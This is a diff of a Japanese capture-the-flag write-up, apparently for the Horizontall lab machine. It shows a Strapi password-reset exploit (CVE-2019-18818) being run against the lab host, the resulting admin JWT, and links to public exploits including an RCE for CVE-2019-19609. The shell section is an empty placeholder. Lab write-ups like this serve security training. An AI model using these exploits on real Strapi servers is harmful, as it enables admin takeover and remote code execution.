@@ -189,16 +189,21 @@ wail, doe, johnという3人のアカウントがあるようだ。
 strapiを[vulmon](https://vulmon.com/searchpage?q=strapi) で調べると
 いくつか見つかった。
 
+- CVE-2019-18818
+- CVE-2019-19609
+
 strapiのバージョンを確認すると、
 ```3.0.0-beta.17.4```であった。
 
-[CVE-2019-18818](https://github.com/rasyidfox/CVE-2019-18818)が使えそうだ。
+[CVE-2019-18818](https://github.com/rasyidfox/CVE-2019-18818)
+[CVE-2019-19609](https://github.com/D3m0nicw0lf/CVE-2019-19609)どちらも使えそうだ。
 
 ![[assets/Pasted image 20220123104111.png]]
 
 ### CVE-2019-18818でログインを試みる
 
 adminのパスワードをhoge123に変更してみるとうまくいった。
+無事にログインできた。
 
 
 ```text
@@ -223,6 +228,13 @@ mq$ python3 exploit.py tekitou@tekitou.com http://api-prod.horizontall.htb hoge1
 [*] Response:
 b'{"jwt":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MywiaXNBZG1pbiI6dHJ1ZSwiaWF0IjoxNjQyOTAyOTY0LCJleHAiOjE2NDU0OTQ5NjR9.Q6nKruRLaUMvDRQvdfcsltXrpBDokOuNKlmBqq3K2pg","user":{"id":3,"username":"admin","email":"admin@horizontall.htb","blocked":null}}'
 ```
+
+
+### CVE-2019-19609でシェルを取得
+
+[]
+
+また、JWT(Json Web Token)は```"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MywiaXNBZG1pbiI6dHJ1ZSwiaWF0IjoxNjQyOTAyOTY0LCJleHAiOjE2NDU0OTQ5NjR9.Q6nKruRLaUMvDRQvdfcsltXrpBDokOuNKlmBqq3K2pg"```ということも分かった。
 
 
 ### ブラウザにログインして、それっぽいID/PWで試し見る
